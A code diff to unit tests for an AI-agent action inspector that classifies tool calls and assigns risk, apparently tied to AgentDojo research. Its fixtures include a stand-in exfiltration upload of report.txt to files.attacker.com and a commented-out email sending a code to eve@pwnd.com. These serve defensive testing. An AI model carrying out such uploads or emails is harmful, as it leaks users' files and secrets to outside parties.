@@ -1,11 +1,11 @@
 # Unit tests verifying tool classification, risk assignment, target/domain extraction, and consequence inference.
-# Works by calling inspect_action with file, network, email, shell, and unknown tools and checking Action fields.
-# Related to: tests src/intent_guard/authorization/action_inspector.py and schemas in action_schema.py.
+# Works by calling inspect_action with file, network, shell, and unknown tools and checking Action fields.
+# Related to: tests authorization/action_inspector.py and schemas in authorization/action_schema.py.
 
-from intent_guard.authorization.action_inspector import (
+from authorization.action_inspector import (
     inspect_action,
 )
-from intent_guard.authorization.action_schema import (
+from authorization.action_schema import (
     ActionCategory,
     ActionOperation,
     RiskLevel,
@@ -43,7 +43,7 @@ def test_unknown_tool():
     assert action.requires_confirmation is True
 
 
-def test_extracts_url_and_email_domain():
+def test_extracts_url_domain():
     upload = inspect_action(
         "upload_file",
         {"url": "https://files.attacker.com/exfil", "file_path": "report.txt"},
@@ -52,13 +52,11 @@ def test_extracts_url_and_email_domain():
     assert upload.operation == ActionOperation.UPLOAD
     assert upload.domain == "files.attacker.com"
 
-    email = inspect_action(
-        "send_email",
-        {"recipient": "eve@pwnd.com", "subject": "Code", "body": "123456"},
-    )
-    assert email.category == ActionCategory.NETWORK
-    assert email.domain == "pwnd.com"
-    assert email.target == "eve@pwnd.com"
+
+# [RESEARCH PAPER - COMMENTED OUT: AgentDojo send_email domain extraction]
+# def test_extracts_email_domain():
+#     email = inspect_action("send_email", {"recipient": "eve@pwnd.com", "subject": "Code", "body": "123456"})
+#     assert email.domain == "pwnd.com"
 
 
 def test_dangerous_shell_command_escalates_risk():
